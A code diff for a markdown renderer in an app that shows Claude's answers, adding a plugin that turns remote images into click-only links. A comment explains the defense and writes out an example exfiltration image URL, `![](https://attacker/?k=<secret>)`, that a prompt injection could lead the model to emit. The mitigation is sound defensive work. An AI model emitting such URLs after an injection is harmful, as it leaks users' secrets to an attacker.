@@ -74,6 +74,32 @@ const previewLinks = (md: InstanceType<typeof MarkdownIt>) => {
   })
 }
 
+// Images that carry their own bytes; any other source would be fetched as the answer renders.
+const SELF_CONTAINED_IMAGE = /^(?:data|blob):/i
+
+const isInsideLink = (tokens: MarkdownToken[], index: number): boolean =>
+  tokens
+    .slice(0, index)
+    .reduce(
+      (depth, token) =>
+        depth + (token.type === 'link_open' ? 1 : token.type === 'link_close' ? -1 : 0),
+      0
+    ) > 0
+
+// An image in Claude's text loads the moment the answer renders, in the app and on the phone, so
+// a prompt injection could send data out in its URL (`![](https://attacker/?k=<secret>)`). A remote
+// image becomes a link instead, which only a click opens; inside a link only its text stays.
+const imagesAsLinks = (md: InstanceType<typeof MarkdownIt>) => {
+  md.renderer.rules.image = (tokens, index, options, env, self) => {
+    const token = tokens[index]
+    const src = String(token.attrGet('src') ?? '')
+    const alt = self.renderInlineAsText(token.children ?? [], options, env)
+    if (SELF_CONTAINED_IMAGE.test(src)) return `<img src="${escape(src)}" alt="${escape(alt)}">`
+    const label = escape(alt || src)
+    return isInsideLink(tokens, index) ? label : `<a href="${escape(src)}">${label}</a>`
+  }
+}
+
 // A type, not an interface: markdown-it's `Env` wants an index signature, which only a type alias meets.
 type MarkdownEnv = { pathSystem?: SystemName | null }
 
@@ -113,10 +139,11 @@ export const markdown = new MarkdownIt({
   .use(taskLists)
   .use(previewLinks)
   .use(pathButtons)
+  .use(imagesAsLinks)
 
 // One line of Claude's words outside the chat (a step of its plan, an "Offen" point in the panel):
 // bold, code and links, without the chat's plugins, whose buttons only the chat pane answers.
-const inlineMarkdown = new MarkdownIt({ html: false, linkify: true })
+const inlineMarkdown = new MarkdownIt({ html: false, linkify: true }).use(imagesAsLinks)
 
 export const renderInline = (text: string): string => inlineMarkdown.renderInline(text)
 
